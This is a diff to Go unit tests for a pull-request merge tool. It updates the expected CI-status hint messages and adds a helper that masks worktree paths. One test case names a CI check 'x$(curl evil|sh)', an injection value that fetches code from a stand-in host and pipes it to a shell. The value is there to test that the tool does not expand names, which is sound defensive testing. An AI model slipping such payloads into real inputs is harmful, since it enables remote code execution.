@@ -241,7 +241,7 @@ func TestMergeChecksCIAndConflicts(t *testing.T) {
 	}{
 		{"running CI", func(h *gh.Head) {
 			h.Checks = append(h.Checks, gh.Check{Name: "check (ubuntu-latest)", Status: "IN_PROGRESS"})
-		}, "PR #21 at sha21 has CI checks that are still running: check (ubuntu-latest); run gh pr checks 21 --repo <owner>/<repo> --watch"},
+		}, "PR #21 at sha21 has CI checks that are still running: check (ubuntu-latest); run bot-sessions -C MAIN info 21 --watch"},
 		{"failed CI", func(h *gh.Head) {
 			h.Checks = append(h.Checks, gh.Check{Name: "check (windows-latest)", Status: "COMPLETED", Conclusion: "FAILURE"})
 		}, `PR #21 at sha21 has failed CI checks: check (windows-latest); to merge without them, run bot-sessions merge 21 --skip-check "check (windows-latest)"`},
@@ -258,6 +258,7 @@ func TestMergeChecksCIAndConflicts(t *testing.T) {
 				return h, nil
 			}
 			code, _, stderr := runMergeCode(e, "20", "21")
+			stderr = maskMain(t, e, stderr)
 			want := "bot-sessions merge: " + tc.stderr + "\nbot-sessions merge: merged nothing\n"
 			if code != 1 || stderr != want {
 				t.Errorf("exit code = %d, stderr = %q, want 1 and %q", code, stderr, want)
@@ -267,6 +268,16 @@ func TestMergeChecksCIAndConflicts(t *testing.T) {
 			}
 		})
 	}
+}
+
+// maskMain replaces the main worktree's quoted path in s with MAIN.
+func maskMain(t *testing.T, e *env, s string) string {
+	t.Helper()
+	worktrees, err := e.git.WorktreePaths(e.dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return strings.ReplaceAll(s, shellQuote(filepath.FromSlash(worktrees[0])), "MAIN")
 }
 
 func TestMergeSkipCheck(t *testing.T) {
@@ -295,7 +306,7 @@ func TestMergeSkipCheck(t *testing.T) {
 		{"name a shell expands, named", []gh.Check{{Name: "x$(curl evil|sh)", Status: "COMPLETED", Conclusion: "FAILURE"}}, []string{"--skip-check", "x$(curl evil|sh)"},
 			"PR #20: skipping failed CI check x$(curl evil|sh)\nmerging PR #20\n", "", []int{20}},
 		{"running check named", []gh.Check{running}, []string{"--skip-check", "check (ubuntu-latest)"}, "",
-			"bot-sessions merge: PR #20 at sha20 has CI checks that are still running: check (ubuntu-latest); run gh pr checks 20 --repo <owner>/<repo> --watch\nbot-sessions merge: merged nothing\n", nil},
+			"bot-sessions merge: PR #20 at sha20 has CI checks that are still running: check (ubuntu-latest); run bot-sessions -C MAIN info 20 --watch\nbot-sessions merge: merged nothing\n", nil},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			e, merged := setMerge(t, targets)
@@ -305,6 +316,7 @@ func TestMergeSkipCheck(t *testing.T) {
 				return h, nil
 			}
 			code, stdout, stderr := runMergeCode(e, append([]string{"20"}, tc.args...)...)
+			stderr = maskMain(t, e, stderr)
 			if stdout != tc.stdout || stderr != tc.stderr || (code == 0) != (tc.stderr == "") {
 				t.Errorf("exit code = %d, stdout = %q, stderr = %q, want stdout %q and stderr %q", code, stdout, stderr, tc.stdout, tc.stderr)
 			}
